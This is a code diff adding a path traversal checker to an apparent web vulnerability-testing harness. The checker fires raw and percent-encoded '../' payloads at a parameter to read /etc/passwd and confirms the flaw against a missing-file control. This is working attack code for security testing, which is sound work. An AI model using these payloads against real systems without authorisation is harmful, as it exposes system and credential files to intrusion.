@@ -652,11 +652,153 @@ class SSTIChecker(_Checker):
         super().__init__(harness, options, **kwargs)
 
 
+# ---- path traversal ---------------------------------------------------------
+
+
+_DEFAULT_PASSWD_SIGNATURE = r"root:[^:\r\n]*:0:0:"
+TRAVERSAL_DEPTH = 8
+
+
+class PathTraversalChecker(_Checker):
+    """Raw and percent-encoded traversal to a real file, with a missing-file control."""
+
+    name = "path_traversal"
+
+    def __init__(
+        self,
+        harness: Any,
+        options: ToolOptions,
+        *,
+        value: str = "",
+        file_path: str = "/etc/passwd",
+        file_signature: str = "",
+        **kwargs: Any,
+    ) -> None:
+        self.value = value.strip() if isinstance(value, str) else ""
+        path_text = file_path.strip() if isinstance(file_path, str) else ""
+        if not path_text.startswith("/") or len(path_text) < 2 or len(path_text) > 200:
+            raise HarnessError("file_path must be an absolute file path such as /etc/passwd")
+        self.file_path = path_text
+        signature_text = file_signature.strip() if isinstance(file_signature, str) else ""
+        if not signature_text:
+            if self.file_path != "/etc/passwd":
+                raise HarnessError(
+                    "file_signature is required when file_path is not /etc/passwd. "
+                    "Pass a short regular expression that matches the file content."
+                )
+            signature_text = _DEFAULT_PASSWD_SIGNATURE
+        try:
+            self.file_pattern = re.compile(signature_text)
+        except re.error as exc:
+            raise HarnessError(f"file_signature is not a valid regular expression: {exc}") from None
+        super().__init__(harness, options, **kwargs)
+
+    def planned_requests(self) -> int:
+        return 4 * self.rounds
+
+    def evaluate(self) -> tuple[str, str, dict[str, Any], list[_Step] | None]:
+        orig = _original_value(self.url, self.param, self.value)
+        prefix = "../" * TRAVERSAL_DEPTH
+        raw_existing = prefix + self.file_path.lstrip("/")
+        encoded_existing = ("%2e%2e%2f" * TRAVERSAL_DEPTH) + urllib.parse.quote(
+            self.file_path.lstrip("/"), safe=""
+        )
+        details: dict[str, Any] = {"file_path": self.file_path, "rounds": []}
+        flags: dict[str, list[bool]] = {"raw": [], "encoded": []}
+        trios: dict[str, list[tuple[_Step, _Step, _Step]]] = {"raw": [], "encoded": []}
+        unclear = ""
+        for r in range(self.rounds):
+            missing_rel = f"gq-missing-{secrets.token_hex(4)}.txt"
+            missing_value = prefix + missing_rel
+            normal = self._send(r, "normal", "baseline file", self._url_with(orig))
+            attack_raw = self._send(
+                r, "attack", "raw traversal", self._url_with(raw_existing, encoded=True)
+            )
+            attack_encoded = self._send(
+                r, "attack", "encoded traversal", self._url_with(encoded_existing, encoded=True)
+            )
+            missing = self._send(
+                r, "control", "missing file control", self._url_with(missing_value, encoded=True)
+            )
+            round_info: dict[str, Any] = {
+                "round": r + 1,
+                "baseline_status": normal.status,
+                "missing_status": missing.status,
+            }
+            if not _usable_baseline(normal):
+                unclear = (
+                    f"baseline request got status {_status_text(normal)}; cannot compare answers"
+                )
+            elif (
+                not _answered(missing) or not _answered(attack_raw) or not _answered(attack_encoded)
+            ):
+                unclear = "a request got no usable answer (network failure or rate limit)"
+            missing_has_signature = bool(self.file_pattern.search(missing.body or ""))
+            normal_has_signature = bool(self.file_pattern.search(normal.body or ""))
+            for variant, attack in (("raw", attack_raw), ("encoded", attack_encoded)):
+                has_signature = bool(self.file_pattern.search(attack.body or ""))
+                tokens_existing = [raw_existing, encoded_existing, missing_value]
+                differs = _fingerprint(attack, tokens_existing) != _fingerprint(
+                    missing, tokens_existing
+                )
+                ok = bool(
+                    _answered(attack)
+                    and has_signature
+                    and not normal_has_signature
+                    and not missing_has_signature
+                    and differs
+                )
+                flags[variant].append(ok)
+                trios[variant].append((normal, attack, missing))
+                round_info[variant] = {
+                    "signature": has_signature,
+                    "missing_signature": missing_has_signature,
+                    "differs_from_missing": differs,
+                }
+            details["rounds"].append(round_info)
+        if unclear:
+            return "unclear", unclear, details, None
+        for variant in ("raw", "encoded"):
+            results = flags[variant]
+            if all(results):
+                decisive = [step for trio in trios[variant] for step in trio]
+                return (
+                    "confirmed",
+                    (
+                        f"path traversal ({variant} payload) confirmed: the real file signature "
+                        f"appeared only in attack answers and differed from the missing-file "
+                        f"control across {self.rounds} rounds"
+                    ),
+                    details,
+                    decisive,
+                )
+            if any(results):
+                return (
+                    "unclear",
+                    (
+                        f"path traversal ({variant} payload) worked in some rounds but not all; "
+                        "repeats did not agree"
+                    ),
+                    details,
+                    None,
+                )
+        return (
+            "not_confirmed",
+            (
+                f"no traversal payload returned the real file signature in place of the "
+                f"missing-file control across {self.rounds} rounds"
+            ),
+            details,
+            None,
+        )
+
+
 # ---- registry ---------------------------------------------------------------
 
 CHECKERS: dict[str, type[_Checker]] = {
     "sqli": SQLiChecker,
     "ssti": SSTIChecker,
+    "path_traversal": PathTraversalChecker,
 }
 
 
@@ -690,7 +832,10 @@ def run_checker(
         "cookie_jar": cookie_jar,
         "rounds": rounds,
     }
-    if name in ("sqli", "ssti"):
+    if name in ("sqli", "ssti", "path_traversal"):
         kwargs["value"] = value
+    if name == "path_traversal":
+        kwargs["file_path"] = extra.get("file_path", "/etc/passwd")
+        kwargs["file_signature"] = extra.get("file_signature", "")
     result = cls(harness, options_obj, **kwargs).execute()
     return json.dumps(result, indent=2, ensure_ascii=False)
